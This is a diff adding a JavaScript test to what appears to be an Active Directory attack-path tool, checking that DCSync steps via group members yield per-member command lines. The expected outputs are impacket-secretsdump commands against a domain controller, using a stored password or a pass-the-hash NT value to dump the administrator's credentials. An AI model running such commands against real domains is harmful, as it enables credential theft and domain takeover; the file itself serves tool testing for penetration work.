@@ -241,6 +241,26 @@ test('hide default routes: path queries go around Domain Users and the built-in 
   assert.equal(Q.run('dcsync', G, {owned, hideDefault: true}).hideable, false, 'non-path queries ignore the switch');
 });
 
+test('group holders: a group never runs a command - one line per member, Loot secret or <PASS>, Active cred first', () => {
+  const r = run('dcsync');
+  const da = r.rows.find(x => x.label === 'DOMAIN ADMINS@CORP.LOCAL').path;
+  assert.deepEqual(Q.stepCommands(G, da, {dcIp: '10.0.0.1'}), [null], 'no "corp.local/DOMAIN ADMINS" line any more');
+  const tom = I('tom.admin'), adm = I('administrator');
+  let sets = Q.stepCommandSets(G, da, {dcIp: '10.0.0.1', secretFor: i => (i === tom ? {kind: 'password', value: 'T0m!'} : null)});
+  assert.deepEqual(sets[0].map(l => [l.label, l.inLoot, l.active, l.command]), [
+    ['tom.admin', true, false, "impacket-secretsdump 'corp.local'/'tom.admin':'T0m!'@10.0.0.1 -just-dc-user administrator"],
+    ['administrator', false, false, "impacket-secretsdump 'corp.local'/'administrator':'<PASS>'@10.0.0.1 -just-dc-user administrator"]]);
+  sets = Q.stepCommandSets(G, da, {dcIp: '10.0.0.1', activeNode: adm, secretFor: i => (i === adm ? {kind: 'nt', value: 'aad3b435b51404eeaad3b435b51404ee'} : null)});
+  assert.equal(sets[0][0].label, 'administrator');
+  assert.equal(sets[0][0].active, true);
+  assert.equal(sets[0][0].command, "impacket-secretsdump -hashes :aad3b435b51404eeaad3b435b51404ee 'corp.local'/'administrator'@10.0.0.1 -just-dc-user administrator");
+  const dcs = Q.stepCommandSets(G, r.rows.find(x => x.label === 'DOMAIN CONTROLLERS@CORP.LOCAL').path, {dcIp: '10.0.0.1'});
+  assert.equal(dcs[0][0].label, 'dc01$');
+  assert.equal(dcs[0][0].warn, 'Needs dc01$ machine-account hash - not substitutable from Loot unless you already own DC01 (chicken-and-egg)');
+  // a user holder is still one line, unlabelled by group
+  assert.equal(Q.stepCommandSets(G, r.rows.find(x => x.label === 'svc_adsync').path, {dcIp: '10.0.0.1'})[0].length, 1);
+});
+
 test('every NEXT step names a card or a hint', () => {
   for (const [k, v] of Object.entries(Q.NEXT)) assert.ok(v.card || v.hint, k);
 });
